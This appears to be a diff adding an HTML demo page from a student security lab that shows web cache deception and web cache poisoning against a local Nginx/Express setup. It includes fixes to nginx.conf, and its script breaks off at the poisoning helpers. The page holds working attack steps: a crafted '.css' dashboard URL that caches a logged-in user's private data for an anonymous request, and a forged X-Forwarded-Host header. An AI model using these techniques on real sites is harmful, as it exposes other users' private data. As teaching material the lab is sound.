@@ -1,0 +1,978 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Web Cache Deception — Live Attack Demo</title>
+  <style>
+    :root {
+      --bg:               #0f1117;
+      --surface:          #1a1d2e;
+      --surface2:         #242840;
+      --border:           #2e3250;
+      --text:             #e2e8f0;
+      --text-dim:         #718096;
+      --victim-accent:    #4299e1;
+      --victim-glow:      rgba(66,153,225,0.12);
+      --attacker-accent:  #e53e3e;
+      --attacker-glow:    rgba(229,62,62,0.12);
+      --success:          #48bb78;
+      --warning:          #f6ad55;
+      --danger:           #fc8181;
+      --green:            #68d391;
+      --cyan:             #76e4f7;
+      --yellow:           #f6e05e;
+    }
+
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+    }
+
+    /* ── Header ────────────────────────────────────── */
+    header {
+      background: var(--surface);
+      border-bottom: 1px solid var(--border);
+      padding: 1rem 2rem;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 0.75rem;
+    }
+    header h1 { font-size: 1.25rem; color: #fff; letter-spacing: -0.01em; }
+    header h1 span { color: var(--attacker-accent); }
+    .subtitle { font-size: 0.78rem; color: var(--text-dim); margin-top: 0.2rem; }
+    .header-right { display: flex; align-items: center; gap: 0.75rem; flex-wrap: wrap; }
+
+    .badge {
+      font-size: 0.73rem;
+      font-family: 'Consolas', monospace;
+      background: var(--surface2);
+      border: 1px solid var(--border);
+      padding: 0.25rem 0.65rem;
+      border-radius: 4px;
+      color: var(--green);
+    }
+    .reset-btn {
+      background: transparent;
+      border: 1px solid var(--border);
+      color: var(--text-dim);
+      padding: 0.35rem 0.85rem;
+      border-radius: 4px;
+      cursor: pointer;
+      font-size: 0.82rem;
+      transition: all 0.2s;
+      font-family: inherit;
+    }
+    .reset-btn:hover { border-color: var(--victim-accent); color: var(--victim-accent); }
+
+    /* ── Steps bar ─────────────────────────────────── */
+    .steps-bar {
+      display: flex;
+      background: var(--surface);
+      border-bottom: 1px solid var(--border);
+      padding: 0 1.5rem;
+      overflow-x: auto;
+    }
+    .step-item {
+      display: flex;
+      align-items: center;
+      gap: 0.45rem;
+      padding: 0.7rem 1.25rem;
+      font-size: 0.82rem;
+      color: var(--text-dim);
+      border-bottom: 2px solid transparent;
+      white-space: nowrap;
+      transition: all 0.3s;
+    }
+    .num {
+      width: 20px; height: 20px;
+      border-radius: 50%;
+      background: var(--surface2);
+      border: 1px solid var(--border);
+      display: flex; align-items: center; justify-content: center;
+      font-size: 0.72rem; font-weight: 700;
+      flex-shrink: 0;
+      transition: all 0.3s;
+    }
+    .step-item.active      { color: var(--text); border-bottom-color: var(--victim-accent); }
+    .step-item.active .num { background: var(--victim-accent); border-color: var(--victim-accent); color: #fff; }
+    .step-item.done        { color: var(--success); }
+    .step-item.done .num   { background: var(--success); border-color: var(--success); color: #fff; }
+    .step-item.atk.active  { border-bottom-color: var(--attacker-accent); }
+    .step-item.atk.active .num { background: var(--attacker-accent); border-color: var(--attacker-accent); }
+
+    /* ── Panels ────────────────────────────────────── */
+    main {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 1.25rem;
+      padding: 1.25rem 2rem;
+      max-width: 1500px;
+      margin: 0 auto;
+    }
+    @media (max-width: 900px) { main { grid-template-columns: 1fr; } }
+
+    .panel {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+    }
+    .victim-panel  { border-top: 3px solid var(--victim-accent); }
+    .attacker-panel{ border-top: 3px solid var(--attacker-accent); }
+
+    .panel-header {
+      padding: 0.9rem 1.25rem;
+      border-bottom: 1px solid var(--border);
+      display: flex;
+      align-items: center;
+      gap: 0.75rem;
+    }
+    .panel-icon {
+      font-size: 1.3rem;
+      width: 34px; height: 34px;
+      border-radius: 6px;
+      display: flex; align-items: center; justify-content: center;
+      flex-shrink: 0;
+    }
+    .victim-panel  .panel-icon { background: var(--victim-glow); }
+    .attacker-panel .panel-icon { background: var(--attacker-glow); }
+    .panel-header h2 { font-size: 0.95rem; font-weight: 600; }
+    .panel-header h2 span { font-weight: 400; font-size: 0.78rem; color: var(--text-dim); }
+    .panel-meta { font-size: 0.73rem; color: var(--text-dim); margin-top: 0.1rem; }
+
+    .panel-actions {
+      padding: 0.75rem 1.25rem;
+      border-bottom: 1px solid var(--border);
+      display: flex;
+      flex-wrap: wrap;
+      gap: 0.5rem;
+    }
+    .btn {
+      padding: 0.42rem 0.9rem;
+      border-radius: 5px;
+      border: 1px solid;
+      font-size: 0.82rem;
+      cursor: pointer;
+      transition: all 0.2s;
+      font-family: inherit;
+      font-weight: 500;
+    }
+    .btn:disabled { opacity: 0.3; cursor: not-allowed; }
+    .vbtn { background: var(--victim-glow); border-color: var(--victim-accent); color: var(--victim-accent); }
+    .vbtn:not(:disabled):hover { background: rgba(66,153,225,0.25); }
+    .abtn { background: var(--attacker-glow); border-color: var(--attacker-accent); color: var(--attacker-accent); }
+    .abtn:not(:disabled):hover { background: rgba(229,62,62,0.25); }
+
+    /* ── Terminal ──────────────────────────────────── */
+    .terminal {
+      font-family: 'Consolas', 'Courier New', monospace;
+      font-size: 0.79rem;
+      background: #080b12;
+      flex: 1;
+      min-height: 340px;
+      max-height: 540px;
+      overflow-y: auto;
+      padding: 1rem 1.1rem;
+      line-height: 1.75;
+    }
+    .terminal .placeholder {
+      color: var(--text-dim); font-style: italic;
+      padding: 2.5rem 1rem; text-align: center;
+    }
+
+    /* terminal elements */
+    .req   { color: var(--yellow); font-weight: 700; margin-bottom: 0.2rem; }
+    .hname { color: var(--cyan); }
+    .hval  { color: var(--text); }
+    .h-important .hname,
+    .h-important .hval { color: var(--warning); }
+    .h-hit  .hname,
+    .h-hit  .hval  { color: var(--danger); font-weight: 700; }
+    .h-miss .hname,
+    .h-miss .hval  { color: var(--warning); }
+    .h-dim  { color: var(--text-dim); }
+
+    hr.div { border: none; border-top: 1px solid var(--border); margin: 0.6rem 0; }
+    .blabel{ color: var(--text-dim); font-size: 0.73rem; margin-bottom: 0.2rem; }
+    .btext { color: var(--text); white-space: pre-wrap; word-break: break-word; }
+    .leak  { background: rgba(229,62,62,0.22); color: var(--danger); border-radius: 2px; padding: 0 2px; }
+
+    /* banners */
+    .banner {
+      border-radius: 5px;
+      padding: 0.65rem 0.9rem;
+      margin-bottom: 0.65rem;
+      font-family: 'Segoe UI', system-ui, sans-serif;
+      font-size: 0.83rem;
+      line-height: 1.5;
+    }
+    .b-success { background: rgba(72,187,120,0.1);  border: 1px solid var(--success);  color: var(--success); }
+    .b-warning { background: rgba(246,173,85,0.1);  border: 1px solid var(--warning);  color: var(--warning); }
+    .b-danger  { background: rgba(229,62,62,0.15);  border: 1px solid var(--attacker-accent); color: var(--danger); font-weight: 700; }
+    .b-info    { background: rgba(66,153,225,0.1);  border: 1px solid var(--victim-accent); color: var(--victim-accent); }
+
+    .url-box {
+      font-family: 'Consolas', monospace;
+      background: var(--surface2);
+      border: 1px solid var(--border);
+      padding: 0.35rem 0.7rem;
+      border-radius: 4px;
+      font-size: 0.79rem;
+      color: var(--green);
+      margin: 0.35rem 0 0.6rem;
+      word-break: break-all;
+    }
+    .url-box .crafted { color: var(--attacker-accent); font-weight: 700; }
+
+    /* spinner */
+    .spin {
+      display: inline-block;
+      width: 12px; height: 12px;
+      border: 2px solid var(--border);
+      border-top-color: var(--victim-accent);
+      border-radius: 50%;
+      animation: spin 0.6s linear infinite;
+      margin-right: 0.5rem;
+      vertical-align: middle;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    /* ── Architecture ──────────────────────────────── */
+    .arch {
+      padding: 1rem 2rem 1.5rem;
+      max-width: 1500px;
+      margin: 0 auto;
+    }
+    .arch-title {
+      font-size: 0.78rem;
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+      color: var(--text-dim);
+      margin-bottom: 0.75rem;
+    }
+    .arch-row {
+      display: flex;
+      align-items: center;
+      flex-wrap: wrap;
+      gap: 0;
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 1rem 1.5rem;
+    }
+    .arch-box {
+      background: var(--surface2);
+      border: 1px solid var(--border);
+      border-radius: 6px;
+      padding: 0.5rem 1rem;
+      text-align: center;
+      min-width: 140px;
+    }
+    .arch-box .at { font-weight: 700; font-size: 0.85rem; }
+    .arch-box .as { font-size: 0.72rem; color: var(--text-dim); margin-top: 0.1rem; }
+    .arch-vuln {
+      border-color: var(--attacker-accent);
+      background: rgba(229,62,62,0.07);
+    }
+    .arch-vuln .at { color: var(--attacker-accent); }
+    .arch-ok   .as { color: var(--success); }
+    .arrow { padding: 0 0.65rem; color: var(--text-dim); font-size: 1rem; }
+    .arch-note {
+      font-size: 0.77rem;
+      color: var(--text-dim);
+      margin-top: 0.75rem;
+      text-align: center;
+    }
+    code { font-family: 'Consolas', monospace; color: var(--warning); font-size: 0.9em; }
+
+    /* ── Shared poison/deception grid (mirrors <main>) ── */
+    .p-main {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 1.25rem;
+      padding: 1.25rem 2rem;
+      max-width: 1500px;
+      margin: 0 auto;
+    }
+    @media (max-width: 900px) { .p-main { grid-template-columns: 1fr; } }
+
+    .section-divider {
+      display: flex;
+      align-items: center;
+      gap: 1rem;
+      padding: 0.5rem 2rem;
+      max-width: 1500px;
+      margin: 0 auto;
+    }
+    .section-divider hr { flex:1; border:none; border-top:1px solid var(--border); }
+    .section-divider span {
+      font-size: 0.72rem;
+      text-transform: uppercase;
+      letter-spacing: 0.08em;
+      color: var(--text-dim);
+      white-space: nowrap;
+    }
+
+    /* ── Mitigation section ── */
+    .fix-panel { border-top: 3px solid var(--success) !important; }
+    .diff-rm  { display:block; font-family:'Consolas',monospace; font-size:0.78rem;
+                color:var(--danger);  background:rgba(229,62,62,.1);
+                border-left:3px solid var(--danger);  padding:0.05rem 0.5rem; }
+    .diff-add { display:block; font-family:'Consolas',monospace; font-size:0.78rem;
+                color:var(--success); background:rgba(72,187,120,.1);
+                border-left:3px solid var(--success); padding:0.05rem 0.5rem; }
+    .diff-ctx { display:block; font-family:'Consolas',monospace; font-size:0.78rem;
+                color:var(--dim); padding:0.05rem 0.5rem; }
+    .gbtn { background:rgba(72,187,120,.12); border-color:var(--success); color:var(--success); }
+    .gbtn:not(:disabled):hover { background:rgba(72,187,120,.25); }
+  </style>
+</head>
+<body>
+
+<!-- ── Header ─────────────────────────────────────────────────────────────── -->
+<header>
+  <div>
+    <h1>Web Cache Deception Lab — <span>Live Attack Demo</span></h1>
+    <div class="subtitle">MITS 6100G — Hack Something Project &nbsp;|&nbsp; CVE-class: WCD / CVE-2021-23336</div>
+  </div>
+  <div class="header-right">
+    <span class="badge" id="url-badge">generating crafted URL…</span>
+    <a href="/burp-guide.html" class="reset-btn" style="text-decoration:none">Burp Suite Guide ↗</a>
+    <button class="reset-btn" onclick="location.reload()">↺ Reset Demo</button>
+  </div>
+</header>
+
+<!-- ── Steps bar ──────────────────────────────────────────────────────────── -->
+<div class="steps-bar">
+  <div class="step-item active" id="s1"><div class="num">1</div>Victim Login</div>
+  <div class="step-item"        id="s2"><div class="num">2</div>Normal Dashboard</div>
+  <div class="step-item"        id="s3"><div class="num">3</div>Prime Cache (MISS)</div>
+  <div class="step-item atk"    id="s4"><div class="num">4</div>Attacker Steals Data (HIT)</div>
+</div>
+
+<!-- ── Panels ─────────────────────────────────────────────────────────────── -->
+<main>
+
+  <!-- Victim Panel -->
+  <div class="panel victim-panel">
+    <div class="panel-header">
+      <div class="panel-icon">👤</div>
+      <div>
+        <h2>Victim Browser <span>— session cookie: connect.sid</span></h2>
+        <div class="panel-meta">Authenticated user · ruchi / password123</div>
+      </div>
+    </div>
+    <div class="panel-actions">
+      <button class="btn vbtn" id="btn1" onclick="doLogin()">1 — Login</button>
+      <button class="btn vbtn" id="btn2" onclick="doDashboard()" disabled>2 — View /dashboard</button>
+      <button class="btn vbtn" id="btn3" onclick="doCrafted()" disabled>3 — Visit Crafted URL</button>
+    </div>
+    <div class="terminal" id="vt">
+      <div class="placeholder">Click "1 — Login" to start.</div>
+    </div>
+  </div>
+
+  <!-- Attacker Panel -->
+  <div class="panel attacker-panel">
+    <div class="panel-header">
+      <div class="panel-icon">🎭</div>
+      <div>
+        <h2>Attacker Browser <span>— NO cookies, NO session</span></h2>
+        <div class="panel-meta">Anonymous · only knows the crafted URL</div>
+      </div>
+    </div>
+    <div class="panel-actions">
+      <button class="btn abtn" id="btn4" onclick="doAttack()" disabled>4 — Request Crafted URL (no cookies)</button>
+    </div>
+    <div class="terminal" id="at">
+      <div class="placeholder">Waiting for victim to prime the cache in Step 3…</div>
+    </div>
+  </div>
+
+</main>
+
+<!-- ── Section divider ───────────────────────────────────────────────────── -->
+<div class="section-divider" style="margin-top:0.5rem">
+  <hr><span>Attack 2 — Web Cache Poisoning</span><hr>
+</div>
+
+<!-- ── Poisoning: description + steps ────────────────────────────────────── -->
+<div style="padding:0 2rem 0;max-width:1500px;margin:0 auto">
+  <div style="margin-bottom:0.5rem">
+    <span style="font-size:1.05rem;font-weight:700;color:#fff">Web Cache Poisoning</span>
+    <span style="font-size:0.78rem;color:var(--text-dim);margin-left:0.75rem">
+      Public <code>/support</code> page — attacker forges <code>X-Forwarded-Host</code> to inject a malicious link that all subsequent visitors receive from cache
+    </span>
+  </div>
+</div>
+
+<div class="steps-bar">
+  <div class="step-item active" id="ps1"><div class="num">1</div>Attacker Poisons Cache</div>
+  <div class="step-item atk"    id="ps2"><div class="num">2</div>Victim Gets Poisoned Page (HIT)</div>
+</div>
+
+<!-- ── Poisoning panels ────────────────────────────────────────────────────── -->
+<div class="p-main">
+
+  <!-- Attacker goes FIRST in poisoning -->
+  <div class="panel attacker-panel">
+    <div class="panel-header">
+      <div class="panel-icon">🎭</div>
+      <div>
+        <h2>Attacker <span>— forges X-Forwarded-Host header</span></h2>
+        <div class="panel-meta">Visits /support first; poisoned response gets stored in cache</div>
+      </div>
+    </div>
+    <div class="panel-actions">
+      <button class="btn abtn" id="pbtn1" onclick="doPoison()">Step 1 — Poison the Cache</button>
+    </div>
+    <div class="terminal" id="pat">
+      <div class="placeholder">Click "Step 1" to inject the forged host header and poison the cache.</div>
+    </div>
+  </div>
+
+  <!-- Victim visits after -->
+  <div class="panel victim-panel">
+    <div class="panel-header">
+      <div class="panel-icon">👤</div>
+      <div>
+        <h2>Victim Browser <span>— normal visit, no special headers</span></h2>
+        <div class="panel-meta">Any user who visits /support after the attacker receives the poisoned page</div>
+      </div>
+    </div>
+    <div class="panel-actions">
+      <button class="btn vbtn" id="pbtn2" onclick="doVictimSupport()" disabled>Step 2 — Victim Visits /support</button>
+    </div>
+    <div class="terminal" id="pvt">
+      <div class="placeholder">Waiting for attacker to poison the cache in Step 1…</div>
+    </div>
+  </div>
+
+</div>
+
+<!-- ── Architecture ───────────────────────────────────────────────────────── -->
+<div class="arch">
+  <div class="arch-title">Lab Architecture</div>
+  <div class="arch-row">
+    <div class="arch-box">
+      <div class="at">Browser</div>
+      <div class="as">Victim / Attacker</div>
+    </div>
+    <div class="arrow">──▶</div>
+    <div class="arch-box arch-vuln">
+      <div class="at">Nginx :8080</div>
+      <div class="as">Reverse proxy + CACHE</div>
+      <div class="as" style="color:var(--attacker-accent);margin-top:0.2rem">proxy_ignore_headers Cache-Control ⚠</div>
+    </div>
+    <div class="arrow">──▶</div>
+    <div class="arch-box arch-ok">
+      <div class="at">Express :3000</div>
+      <div class="as">Backend (internal only)</div>
+      <div class="as" style="color:var(--success);margin-top:0.2rem">Cache-Control: private, no-store ✓</div>
+    </div>
+  </div>
+  <div class="arch-note">
+    The backend behaves correctly. The vulnerability is entirely in Nginx discarding
+    <code>Cache-Control: private, no-store</code> for static-looking extensions.
+  </div>
+</div>
+
+<!-- ── Section divider ───────────────────────────────────────────────────── -->
+<div class="section-divider" style="margin-top:0.5rem">
+  <hr><span>Stage 4 — Mitigation &amp; Defense</span><hr>
+</div>
+
+<!-- ── Mitigation header ────────────────────────────────────────────── -->
+<div style="padding:0 2rem 0.75rem;max-width:1500px;margin:0 auto">
+  <div style="margin-bottom:0.5rem">
+    <span style="font-size:1.05rem;font-weight:700;color:#fff">Mitigation</span>
+    <span style="font-size:0.78rem;color:var(--text-dim);margin-left:0.75rem">
+      Edit <code>nginx/nginx.conf</code> as shown → rebuild → click <em>Verify</em> to confirm each attack is blocked
+    </span>
+  </div>
+  <div style="background:var(--surface);border:1px solid var(--border);border-radius:8px;padding:0.65rem 1.25rem;display:flex;align-items:center;gap:1rem">
+    <span style="font-size:0.73rem;color:var(--dim)">Rebuild after editing:</span>
+    <code style="color:var(--green);font-size:0.83rem">docker compose up --build -d</code>
+    <span style="font-size:0.73rem;color:var(--dim);margin-left:auto">Or copy <code>nginx/nginx-fixed.conf</code> → <code>nginx/nginx.conf</code> for all fixes at once</span>
+  </div>
+</div>
+
+<!-- ── Mitigation panels ───────────────────────────────────────────────── -->
+<div class="p-main">
+
+  <!-- WCD Fix -->
+  <div class="panel fix-panel">
+    <div class="panel-header">
+      <div class="panel-icon" style="background:rgba(72,187,120,.12)">🛡️</div>
+      <div>
+        <h2 style="color:var(--success)">WCD Fix — nginx.conf <span>static-extension location block</span></h2>
+        <div class="panel-meta">Remove proxy_ignore_headers • add cookie-based cache bypass</div>
+      </div>
+    </div>
+    <div class="panel-actions">
+      <button class="btn gbtn" id="vbtn-wcd" onclick="verifyWCDFix()">Verify WCD Fix</button>
+    </div>
+    <div class="terminal" style="min-height:auto;padding:0.9rem 1.1rem">
+      <div style="color:var(--dim);font-size:0.7rem;margin-bottom:0.5rem">nginx/nginx.conf — inside <code>location ~* \.(css|js|…)$</code> block</div>
+      <span class="diff-ctx">    proxy_cache_valid  200 10m;</span>
+      <span class="diff-rm">    proxy_ignore_headers Cache-Control Expires Set-Cookie;  ← REMOVE</span>
+      <span class="diff-add">    proxy_no_cache     $http_cookie;                         ← ADD</span>
+      <span class="diff-add">    proxy_cache_bypass $http_cookie;                         ← ADD</span>
+      <span class="diff-ctx">    proxy_cache_key    &quot;$scheme$proxy_host$uri&quot;;</span>
+      <div style="margin-top:0.9rem;color:var(--dim);font-size:0.7rem;margin-bottom:0.5rem">Optional backend fix — server.js (removes path-info leniency)</div>
+      <span class="diff-rm">    app.get('/dashboard*', …    ← CHANGE wildcard to exact match</span>
+      <span class="diff-add">    app.get('/dashboard',  …    ← exact match only</span>
+      <span class="diff-add">    app.get('/dashboard/*', (req,res)=&gt;res.status(404).send('Not found'));</span>
+    </div>
+  </div>
+
+  <!-- WCP Fix -->
+  <div class="panel fix-panel">
+    <div class="panel-header">
+      <div class="panel-icon" style="background:rgba(72,187,120,.12)">🛡️</div>
+      <div>
+        <h2 style="color:var(--success)">WCP Fix — nginx.conf <span>/support location block</span></h2>
+        <div class="panel-meta">Strip X-Forwarded-Host • include it in cache key</div>
+      </div>
+    </div>
+    <div class="panel-actions">
+      <button class="btn gbtn" id="vbtn-wcp" onclick="verifyWCPFix()">Verify WCP Fix</button>
+    </div>
+    <div class="terminal" style="min-height:auto;padding:0.9rem 1.1rem">
+      <div style="color:var(--dim);font-size:0.7rem;margin-bottom:0.5rem">nginx/nginx.conf — inside <code>location = /support</code> block</div>
+      <span class="diff-rm">    proxy_set_header   X-Forwarded-Host $http_x_forwarded_host;  ← REMOVE</span>
+      <span class="diff-add">    proxy_set_header   X-Forwarded-Host &quot;&quot;;  ← ADD (strip header)</span>
+      <span class="diff-rm">    proxy_cache_key    &quot;$scheme$proxy_host$uri&quot;;  ← CHANGE</span>
+      <span class="diff-add">    proxy_cache_key    &quot;$scheme$proxy_host$uri:$http_x_forwarded_host&quot;;  ← ADD to key</span>
+      <div style="margin-top:0.9rem;color:var(--dim);font-size:0.7rem;margin-bottom:0.5rem">Optional backend fix — server.js (validate X-Forwarded-Host before reflecting)</div>
+      <span class="diff-rm">    const host = req.get('X-Forwarded-Host') || req.get('host');  ← REPLACE</span>
+      <span class="diff-add">    const fwd = req.get('X-Forwarded-Host');</span>
+      <span class="diff-add">    const ok  = ['localhost:8080','localhost'];</span>
+      <span class="diff-add">    const host = ok.includes(fwd) ? fwd : req.get('host');</span>
+    </div>
+  </div>
+
+</div>
+
+<!-- ── Verify output panels ─────────────────────────────────────────────── -->
+<div class="p-main" style="margin-top:0">
+  <div class="panel fix-panel">
+    <div class="panel-header" style="padding:0.55rem 1.25rem">
+      <h2 style="font-size:0.85rem;color:var(--success)">WCD Verification Result</h2>
+    </div>
+    <div class="terminal" id="wcd-verify">
+      <div class="placeholder">Click "Verify WCD Fix" after applying the fix and rebuilding.</div>
+    </div>
+  </div>
+  <div class="panel fix-panel">
+    <div class="panel-header" style="padding:0.55rem 1.25rem">
+      <h2 style="font-size:0.85rem;color:var(--success)">WCP Verification Result</h2>
+    </div>
+    <div class="terminal" id="wcp-verify">
+      <div class="placeholder">Click "Verify WCP Fix" after applying the fix and rebuilding.</div>
+    </div>
+  </div>
+</div>
+
+<script>
+  // Use a timestamped URL so the cache is always cold on each page load.
+  // This means Step 3 always gets MISS and Step 4 always gets HIT.
+  const craftedUrl = `/dashboard/report-${Date.now()}.css`;
+
+  document.getElementById('url-badge').textContent = `Crafted URL: ${craftedUrl}`;
+
+  // ── Utilities ──────────────────────────────────────────────────────────────
+
+  const vt = () => document.getElementById('vt');
+  const at = () => document.getElementById('at');
+
+  function set(el, html)    { el.innerHTML = html; }
+  function append(el, html) { el.innerHTML += html; el.scrollTop = el.scrollHeight; }
+
+  function esc(s) {
+    return String(s)
+      .replace(/&/g,'&amp;').replace(/</g,'&lt;')
+      .replace(/>/g,'&gt;').replace(/"/g,'&quot;');
+  }
+
+  function spinHtml(msg) {
+    return `<span class="spin"></span><span style="color:var(--text-dim)">${esc(msg)}</span>`;
+  }
+
+  function stepDone(n) {
+    const el = document.getElementById(`s${n}`);
+    el.classList.remove('active');
+    el.classList.add('done');
+  }
+  function stepActive(n) {
+    for (let i=1;i<=4;i++) {
+      const el = document.getElementById(`s${i}`);
+      el.classList.remove('active');
+      if (i < n) el.classList.add('done'); else el.classList.remove('done');
+    }
+    document.getElementById(`s${n}`).classList.add('active');
+  }
+
+  function renderHeaders(headers) {
+    const important = new Set(['cache-control','set-cookie','location','content-type']);
+    let html = '';
+    headers.forEach((v, k) => {
+      const lo = k.toLowerCase();
+      let cls;
+      if (lo === 'x-cache-status') {
+        cls = v === 'HIT' ? 'h-hit' : 'h-miss';
+      } else if (important.has(lo)) {
+        cls = 'h-important';
+      } else {
+        cls = 'h-dim';
+      }
+      html += `<div class="${cls}"><span class="hname">${esc(k)}</span>: <span class="hval">${esc(v)}</span></div>`;
+    });
+    return html;
+  }
+
+  // Highlight sensitive data patterns in an already-escaped HTML string
+  function highlightLeaks(escaped) {
+    const patterns = [
+      /(\d{4}-\d{4}-\d{4}-\d{4})/g,
+      /(\$[\d,]+\.\d{2})/g,
+      /(\*{3}-\*{2}-\d{4})/g,
+      /(ruchi@[^\s&lt;&quot;]+)/g,
+      /(\+1 \(\d{3}\) \d{3}-\d{4})/g,
+    ];
+    for (const p of patterns) {
+      escaped = escaped.replace(p, '<span class="leak">$1</span>');
+    }
+    return escaped;
+  }
+
+  // ── Step 1: Login ──────────────────────────────────────────────────────────
+  async function doLogin() {
+    document.getElementById('btn1').disabled = true;
+    stepActive(1);
+    set(vt(), spinHtml('POST /login …'));
+    try {
+      const resp = await fetch('/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+        body: 'username=ruchi&password=password123',
+        credentials: 'include',
+        redirect: 'follow',
+      });
+      const body = await resp.text();
+
+      let h = '';
+      h += `<div class="banner b-success">✓ Login successful — session cookie stored by browser (connect.sid). Redirect to /dashboard followed.</div>`;
+      h += `<div class="req">POST /login HTTP/1.1  →  302 Found  →  GET /dashboard (redirect followed)</div>`;
+      h += `<div style="margin:.35rem 0 .2rem;color:var(--text-dim);font-size:.72rem">Key headers from /login response:</div>`;
+      h += `<div class="h-important"><span class="hname">Set-Cookie</span>: <span class="hval">connect.sid=…; Path=/; HttpOnly; SameSite=Lax</span></div>`;
+      h += `<div class="h-dim"><span class="hname">Location</span>: <span class="hval">/dashboard</span></div>`;
+      h += `<hr class="div">`;
+      h += `<div style="margin:.2rem 0;color:var(--text-dim);font-size:.72rem">Final response (GET /dashboard — ${resp.status}):</div>`;
+      h += renderHeaders(resp.headers);
+      h += `<hr class="div">`;
+      h += `<div class="blabel">Response body:</div>`;
+      h += `<div class="btext">${esc(body)}</div>`;
+
+      set(vt(), h);
+      document.getElementById('btn2').disabled = false;
+      stepActive(2);
+    } catch(e) {
+      set(vt(), `<div style="color:var(--danger)">Error: ${esc(e.message)}</div>`);
+      document.getElementById('btn1').disabled = false;
+    }
+  }
+
+  // ── Step 2: Normal dashboard visit ────────────────────────────────────────
+  async function doDashboard() {
+    document.getElementById('btn2').disabled = true;
+    set(vt(), spinHtml('GET /dashboard …'));
+    try {
+      const resp = await fetch('/dashboard', { credentials: 'include' });
+      const body = await resp.text();
+      const cs   = resp.headers.get('X-Cache-Status');
+
+      let h = '';
+      h += `<div class="banner b-info">✓ Normal dashboard — no static-looking extension in URL, so Nginx passes through without caching.</div>`;
+      h += `<div class="req">GET /dashboard HTTP/1.1</div>`;
+      h += `<div style="margin:.35rem 0 .2rem;color:var(--text-dim);font-size:.72rem">Response headers:</div>`;
+      h += renderHeaders(resp.headers);
+      if (!cs) {
+        h += `<div style="color:var(--text-dim);font-size:.72rem;margin-top:.25rem">↳ No X-Cache-Status — Nginx used the default location block (no caching).</div>`;
+      }
+      h += `<hr class="div">`;
+      h += `<div class="blabel">Response body:</div>`;
+      h += `<div class="btext">${esc(body)}</div>`;
+
+      set(vt(), h);
+      document.getElementById('btn3').disabled = false;
+      stepActive(3);
+    } catch(e) {
+      set(vt(), `<div style="color:var(--danger)">Error: ${esc(e.message)}</div>`);
+      document.getElementById('btn2').disabled = false;
+    }
+  }
+
+  // ── Step 3: Victim visits crafted URL — primes the cache ──────────────────
+  async function doCrafted() {
+    document.getElementById('btn3').disabled = true;
+
+    let h = '';
+    h += `<div class="banner b-warning">Victim visiting crafted URL — this will prime the Nginx cache…</div>`;
+    h += `<div class="url-box">GET <span class="crafted">${esc(craftedUrl)}</span></div>`;
+    h += spinHtml('Fetching…');
+    set(vt(), h);
+
+    try {
+      const resp = await fetch(craftedUrl, { credentials: 'include' });
+      const body = await resp.text();
+      const cs   = resp.headers.get('X-Cache-Status') || '—';
+
+      h = '';
+      h += `<div class="banner b-warning">
+        ⚡ Cache primed! Nginx saw the <code>.css</code> extension, proxied to Express, and stored the response — ignoring <code>Cache-Control: private, no-store</code>.<br>
+        <strong>X-Cache-Status: ${esc(cs)}</strong>
+      </div>`;
+      h += `<div class="req">GET ${esc(craftedUrl)} HTTP/1.1</div>`;
+      h += `<div style="margin:.35rem 0 .2rem;color:var(--text-dim);font-size:.72rem">Response headers:</div>`;
+      h += renderHeaders(resp.headers);
+      h += `<hr class="div">`;
+      h += `<div class="blabel">Response body (private data — cached by Nginx at this URL):</div>`;
+      h += `<div class="btext">${esc(body)}</div>`;
+
+      set(vt(), h);
+      stepDone(3);
+
+      // Update attacker panel
+      document.getElementById('btn4').disabled = false;
+      set(at(), `<div class="banner b-warning">Cache primed at <code>${esc(craftedUrl)}</code>.<br>Click Step 4 to steal the data — no cookies required.</div>`);
+      stepActive(4);
+    } catch(e) {
+      set(vt(), `<div style="color:var(--danger)">Error: ${esc(e.message)}</div>`);
+      document.getElementById('btn3').disabled = false;
+    }
+  }
+
+  // ── Step 4: Attacker — no cookies — gets cached private data ─────────────
+  async function doAttack() {
+    document.getElementById('btn4').disabled = true;
+    set(at(), spinHtml('GET ' + craftedUrl + '  (credentials: omit — no cookies sent) …'));
+
+    try {
+      const resp = await fetch(craftedUrl, {
+        credentials: 'omit',   // ← no cookies, pure anonymous request
+      });
+      const body = await resp.text();
+      const cs   = resp.headers.get('X-Cache-Status') || '—';
+      const isHit = cs === 'HIT';
+
+      let h = '';
+      if (isHit) {
+        h += `<div class="banner b-danger">
+          ⚠ PRIVATE DATA LEAK CONFIRMED — X-Cache-Status: HIT<br>
+          <span style="font-weight:400;font-size:.8rem">No cookies. No login. No session.<br>
+          Attacker received ruchi's private account data straight from the Nginx cache.</span>
+        </div>`;
+      } else {
+        h += `<div class="banner b-warning">X-Cache-Status: ${esc(cs)} — cache may have expired. Re-run Step 3.</div>`;
+      }
+
+      h += `<div class="req">GET ${esc(craftedUrl)} HTTP/1.1</div>`;
+      h += `<div style="color:var(--text-dim);font-size:.72rem;margin:.2rem 0 .35rem">No Cookie header — attacker is completely unauthenticated.</div>`;
+      h += `<div style="margin-bottom:.2rem;color:var(--text-dim);font-size:.72rem">Response headers:</div>`;
+      h += renderHeaders(resp.headers);
+      h += `<hr class="div">`;
+      h += `<div class="blabel">Response body — SENSITIVE DATA exposed from cache (highlighted):</div>`;
+      h += `<div class="btext">${highlightLeaks(esc(body))}</div>`;
+
+      set(at(), h);
+      if (isHit) stepDone(4);
+      else        stepActive(4);
+    } catch(e) {
+      set(at(), `<div style="color:var(--danger)">Error: ${esc(e.message)}</div>`);
+      document.getElementById('btn4').disabled = false;
+    }
+  }
+
+  // ── Poisoning helpers ─────────────────────────────────────────────────────
+  const pat = () => document.getElementById('pat');
+  const pvt = () => document.getElementById('pvt');
+
